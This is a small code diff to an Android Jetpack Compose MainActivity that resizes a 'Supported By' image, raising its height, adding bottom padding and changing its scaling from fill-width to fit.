@@ -1107,9 +1101,10 @@ class MainActivity : ComponentActivity() {
                     contentDescription = "Supported By",
                     modifier = Modifier
                         .fillMaxWidth()
-                        .height(100.dp)
-                        .align(Alignment.BottomCenter),
-                    contentScale = ContentScale.FillWidth
+                        .height(140.dp)
+                        .align(Alignment.BottomCenter)
+                        .padding(bottom = 48.dp),
+                    contentScale = ContentScale.Fit
                 )
             }
         }
